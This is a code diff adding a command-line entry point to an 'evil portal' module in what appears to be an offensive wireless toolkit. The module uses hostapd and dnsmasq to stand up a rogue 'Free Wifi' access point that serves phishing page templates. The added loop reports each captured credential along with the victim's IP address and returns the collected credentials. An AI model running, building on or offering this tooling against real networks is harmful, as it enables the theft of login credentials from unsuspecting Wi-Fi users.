@@ -8,8 +8,9 @@ All subprocess calls use argv[] — no shell=True, no string interpolation.
 """
 from __future__ import annotations
 
+import time
 from pathlib import Path
-from typing import Any
+from typing import Any, Callable
 
 
 from flint.core.dependency import Dependency
@@ -56,6 +57,53 @@ BACK    Exit
         Dependency(name="hostapd", required=True),
         Dependency(name="dnsmasq", required=True),
     ]
+
+    cli_params: list[ParamDef] = [
+        ParamDef(key="ssid", label="SSID", type="string", default="Free Wifi"),
+        ParamDef(key="template", label="Template", type="enum",
+                 default=_TEMPLATE_KEYS[0], choices=_TEMPLATE_KEYS),
+        ParamDef(key="iface", label="Iface", type="string", default="wlan0"),
+        ParamDef(key="allow_internet", label="Internet", type="bool", default=False),
+    ]
+
+    def cli_run(
+        self,
+        ctx: Any,
+        args: dict,
+        emit: Callable[[dict], None],
+        should_stop: Callable[[], bool],
+    ) -> None:
+        if EVIL_PORTAL_RUNTIME.running:
+            emit({"type": "line", "text": "evil portal is already running"})
+            return
+
+        template_key = str(args.get("template", _TEMPLATE_KEYS[0]))
+        template_html = _TEMPLATES.get(template_key, list(_TEMPLATES.values())[0])
+        EVIL_PORTAL_RUNTIME.start(
+            ssid=str(args.get("ssid", "Free Wifi")),
+            iface=str(args.get("iface", "wlan0")),
+            template_key=template_key,
+            template_html=template_html,
+            allow_internet=bool(args.get("allow_internet", False)),
+            ctx=ctx,
+        )
+        emit({"type": "line", "text": f"portal starting: ssid={EVIL_PORTAL_RUNTIME.ssid} "
+                                       f"iface={EVIL_PORTAL_RUNTIME.iface}"})
+
+        reported = 0
+        while EVIL_PORTAL_RUNTIME.running and not should_stop():
+            creds = EVIL_PORTAL_RUNTIME.credentials
+            for entry in creds[reported:]:
+                emit({"type": "line",
+                      "text": f"credential captured from {entry['ip']}: {entry['fields']}"})
+            reported = len(creds)
+            time.sleep(0.5)
+
+        EVIL_PORTAL_RUNTIME.stop(ctx)
+        error = EVIL_PORTAL_RUNTIME.error
+        if error:
+            emit({"type": "line", "text": f"error: {error}"})
+        emit({"type": "result", "data": {"credentials": EVIL_PORTAL_RUNTIME.credentials}})
 
     def __init__(self) -> None:
         self._param_screen: ParamScreen | None = None
